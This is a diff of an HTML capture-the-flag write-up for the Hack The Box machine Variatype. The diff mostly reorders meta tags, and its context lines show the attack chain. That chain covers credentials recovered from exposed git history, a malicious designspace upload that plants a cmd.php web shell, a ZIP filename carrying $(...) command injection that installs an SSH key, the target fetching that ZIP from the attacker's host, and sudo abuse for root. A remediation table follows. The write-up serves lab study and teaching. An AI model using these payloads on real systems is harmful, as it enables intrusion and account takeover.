@@ -4,10 +4,22 @@
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
   <title>HTB Variatype Write-up: Exposed Git to Root | SVFEAR</title>
-  <meta name="description" content="Hack The Box Variatype (Medium, Linux) write-up by Svfear: exposed Git history, credential extraction, malicious designspace file write to RCE, ZIP filename injection and sudo script privilege escalation. Flags redacted."/>
+<meta name="description" content="HTB Variatype (Linux): exposed Git history, credential extraction, a malicious designspace file to RCE, then sudo escalation.">
+<link rel="canonical" href="https://svfear.github.io/cyberseeker/variatype-htb-writeup.html">
+<meta property="og:site_name" content="Ahmed Mahmoud (svfear)">
+<meta property="og:title" content="HTB Variatype Write-up: Exposed Git to Root">
+<meta property="og:description" content="HTB Variatype (Linux): exposed Git history, credential extraction, a malicious designspace file to RCE, then sudo escalation.">
+<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://svfear.github.io/cyberseeker/variatype-htb-writeup.html">
+<meta property="og:type" content="article">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="HTB Variatype Write-up: Exposed Git to Root">
+<meta name="twitter:description" content="HTB Variatype (Linux): exposed Git history, credential extraction, a malicious designspace file to RCE, then sudo escalation.">
+<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
   <meta name="author" content="Ahmed Mahmoud (Svfear)"/>
   <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"HTB Variatype Write-up: Exposed Git to Root","author":{"@type":"Person","name":"Ahmed Mahmoud","alternateName":"Svfear","url":"https://svfear.github.io/cyberseeker/"},"url":"https://svfear.github.io/cyberseeker/variatype-htb-writeup.html","image":"https://svfear.github.io/cyberseeker/og-variatype.jpg","about":"Hack The Box Variatype, Medium Linux machine","keywords":"Hack The Box, Variatype, designspace file write, ZIP filename injection, Linux privilege escalation, penetration testing write-up","datePublished":"2026-12-01","dateModified":"2026-12-01"}</script>
-  <link rel="canonical" href="https://svfear.github.io/cyberseeker/variatype-htb-writeup.html"/>
   <style>
     :root {
       --bg:#07130b;
@@ -117,7 +129,6 @@
 .sv-table td{color:#c9c9c9;padding:7px 10px;border-bottom:1px solid #222;vertical-align:top}
 .sv-table td code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:12px}
 </style>
-
 <!-- ===== SVFEAR REBRAND PREVIEW LAYER ===== -->
 <style id="svfear-brand">
 .nav-logo,.site-bar-logo,.foot-brand{display:inline-flex;align-items:center;gap:.6rem;letter-spacing:.16em;font-weight:700}
@@ -141,17 +152,6 @@
 <link rel="stylesheet" href="fonts.css">
 <link rel="stylesheet" href="article.css">
 <link rel="stylesheet" href="v2.css">
-<meta property="og:title" content="HTB Variatype Write-up: Exposed Git to Root | SVFEAR">
-<meta property="og:description" content="Hack The Box Variatype (Medium, Linux) write-up by Svfear: exposed Git history, credential extraction, malicious designspace file write to RCE, ZIP filename injection and sudo script privilege esca... Last updated 22 Dec 2026.">
-<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
-<meta property="og:image:width" content="1200">
-<meta property="og:image:height" content="630">
-<meta property="og:url" content="https://svfear.github.io/cyberseeker/variatype-htb-writeup.html">
-<meta property="og:type" content="website">
-<meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:title" content="HTB Variatype Write-up: Exposed Git to Root | SVFEAR">
-<meta name="twitter:description" content="Hack The Box Variatype (Medium, Linux) write-up by Svfear: exposed Git history, credential extraction, malicious designspace file write to RCE, ZIP filename injection and sudo script privilege esca... Last updated 22 Dec 2026.">
-<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
 <link rel="stylesheet" href="nav.css">
 </head>
 <body>
@@ -204,7 +204,6 @@
     <a target="_blank" rel="noopener noreferrer" class="bar-cv" href="resume.pdf">CV</a>
   </div>
 </header>
-
 <div class="pbar"></div>
 <main class="wrap">
   <div class="art-top">
@@ -220,7 +219,6 @@
       <div><dt>Evidence</dt><dd>Findings table<small>Command log</small></dd></div>
     </dl>
   </div>
-
   <div class="art-layout">
     <aside class="toc" id="toc" aria-label="Contents"></aside>
     <article class="art-body">
@@ -241,7 +239,6 @@
     <p><strong>Target:</strong> <code>variatype.htb</code>, <code>portal.variatype.htb</code> (<code>10.129.202.93</code>)<br>
 <strong>Attack Path:</strong> Exposed <code>.git</code> → Unreachable commit credentials → designspace file-write RCE → ZIP filename injection (<code>steve</code>) → <code>sudo</code> Python script abuse (<code>root</code>)</p>
 <hr />
-
     <section class="cs" aria-label="Case study record">
   <p class="cs-k"><span>Case study record</span><span class="cs-meta">Hack The Box &middot; Linux &middot; authorised lab</span></p>
   <dl class="cs-list">
@@ -257,7 +254,6 @@
     <div><dt>Lessons</dt><dd>The first hop was not an exploit but a repository history left in the web root, and the rest followed from code that trusted its input.</dd></div>
   </dl>
 </section>
-
 <section id="s1-enumeration-and-recon" class="card">
       <h2>1. Enumeration and recon</h2>
       <p>We begin with a full TCP port scan against the target to identify open ports and services:</p>
@@ -273,7 +269,6 @@ git reflog show --all
 git show 6f021da</code></pre>
       <p>Commit <code>6f021da</code> exposes credentials for a lab account (credentials redacted).</p>
     </section>
-
     <section id="s2-initial-access" class="card">
       <h2>2. Initial access (foothold)</h2>
       <p>Authenticating via <code>POST /</code> on <code>http://portal.variatype.htb/</code> establishes a session and redirects to <code>/dashboard.php</code>:</p>
@@ -283,7 +278,6 @@ git show 6f021da</code></pre>
       <p><strong>CVE-2025-66034 attribution audit:</strong> this foothold is <em>not</em> CVE-2025-66034, and the attribution has been removed. The official advisory (<a target="_blank" href="https://github.com/advisories/GHSA-768j-98cg-p3fv" rel="noopener noreferrer">GHSA-768j-98cg-p3fv</a>) and the fontTools 4.60.1 source place that vulnerability in <code>fontTools.varLib.main()</code>: an unsanitised <code>&lt;variable-font filename="..."&gt;</code> path traversal combined with XML injection in <code>labelname</code> elements, reached through the <code>fonttools varLib</code> CLI or any code calling <code>fontTools.varLib.main()</code>. The fontTools codebase contains no <code>public.fontValidator</code> handling at all, and nothing in the notes shows the portal invoking <code>fontTools.varLib.main()</code> or records the fontTools version installed on the target. The exploited behavior is the portal's own unsafe <code>.designspace</code> parsing, not vulnerable fontTools code.</p>
       <pre><code>mkdir -p ~/htb/variatype/exploit && cd ~/htb/variatype/exploit
 python3 -c "from fontTools.ttLib import TTFont; f=TTFont(); f.save('source-light.ttf'); f.save('source-regular.ttf')"
-
 cat &lt;&lt;EOF &gt; exploit.designspace
 &lt;?xml version="1.0" encoding="UTF-8"?&gt;
 &lt;designspace format="5.0"&gt;
@@ -307,29 +301,24 @@ cat &lt;&lt;EOF &gt; exploit.designspace
   &lt;/lib&gt;
 &lt;/designspace&gt;
 EOF
-
 curl -s -b "PHPSESSID=$COOKIE" -X POST 'http://portal.variatype.htb/process.php' \
   -F "designspace=@exploit.designspace" \
   -F "source_light=@source-light.ttf" \
   -F "source_regular=@source-regular.ttf"
-
 curl -s "http://portal.variatype.htb/files/cmd.php?cmd=id"
 # uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
     </section>
-
     <section id="s3-pivot-to-user" class="card">
       <h2>3. Pivot to user</h2>
       <p>From <code>www-data</code>, enumeration of the font pipeline (<code>ls -la /opt/font-tools/</code>) and scheduled tasks (<code>cat /etc/crontab</code>) shows a scheduled font-processing workflow that picks up ZIP archives. The processor passes an archive entry's filename unsanitized into a shell command, so a filename that embeds a <code>$(...)</code> command substitution is executed by the shell when the archive is processed. The execution trigger is the scheduled run itself: we drop the archive in a world-writable location and wait for the processor to handle it. We embed a command that creates <code>/home/steve/.ssh</code> and installs our public key as <code>authorized_keys</code>, giving us SSH access as <code>steve</code>:</p>
       <pre><code>ssh-keygen -t ed25519 -f ~/htb/variatype/steve_key -N "" -C "steve@htb"
 PUBKEY=$(cat ~/htb/variatype/steve_key.pub)
-
 python3 -c "
 import zipfile
 with zipfile.ZipFile('evil.zip', 'w') as z:
     info = zipfile.ZipInfo('a\"\$(mkdir -p /home/steve/.ssh && echo $PUBKEY > /home/steve/.ssh/authorized_keys)\"b')
     z.writestr(info, 'pwned')
 "
-
 python3 -m http.server 80</code></pre>
       <pre><code>curl -s "http://portal.variatype.htb/files/cmd.php?cmd=curl -o /dev/shm/evil.zip http://10.10.14.6/evil.zip"
 curl -s "http://portal.variatype.htb/files/cmd.php?cmd=ls -la /opt/font-tools/"
@@ -339,7 +328,6 @@ curl -s "http://portal.variatype.htb/files/cmd.php?cmd=cat /etc/crontab"</code><
 cat ~/user.txt
 # Flag: 49c8d497d9dfac839959c9dd--------</code></pre>
     </section>
-
     <section id="s4-privilege-escalation" class="card">
       <h2>4. Privilege escalation to root</h2>
       <p>Using the obtained account, <code>sudo -l</code> shows passwordless execution of <code>/opt/font-tools/install_validator.py</code> as <code>root</code>:</p>
@@ -353,7 +341,6 @@ ssh -i ~/htb/variatype/root_key root@10.129.202.93
 cat /root/root.txt
 # Flag: cfeb77ef23c88751975ff325--------</code></pre>
     </section>
-
     <section id="s5-mitigations-and-lessons" class="card">
       <h2>5. Findings, severity &amp; remediation</h2>
       <table class="sv-table"><thead><tr><th>Finding</th><th>Severity</th><th>Impact</th><th>Remediation</th></tr></thead><tbody>
@@ -363,7 +350,6 @@ cat /root/root.txt
 <tr><td>sudo <code>NOPASSWD</code> on <code>install_validator.py</code> with a wildcard argument (root URL fetch and install)</td><td>Critical</td><td>The script downloads and installs a file from an attacker-controlled URL as root, allowing a root SSH key to be planted: full host compromise.</td><td>Avoid wildcard arguments in sudoers, and audit root-executed scripts for unsafe file operations and untrusted downloads.</td></tr>
 </tbody></table>
     </section>
-
         <section id="references" class="card">
       <h2>References</h2>
       <ul>
@@ -383,14 +369,12 @@ cat /root/root.txt
     </section>
     </article>
   </div>
-
   <div class="art-end">
     <a class="btn" href="smarthire-htb-writeup.html">&larr; SmartHire</a>
     <a class="btn pri" href="cat-htb-writeup.html">Cat &rarr;</a>
     <span class="sp"></span>
     <a class="btn" href="index.html#contact">Contact</a>
   </div>
-
   <footer class="foot">
       <p class="stamp">Last updated <time datetime="2026-12-22">22 Dec 2026</time></p>
           <span>&copy; 2026 Ahmed Mahmoud</span>
@@ -399,7 +383,6 @@ cat /root/root.txt
     <span class="sp"><button class="kbtn" type="button" data-cmdk><kbd>&#8984;K</kbd> search</button></span>
   </footer>
 </main>
-
 <button class="up" type="button" aria-label="Back to top">&#8593;</button>
 <script src="v2.js" defer></script>
 </body>
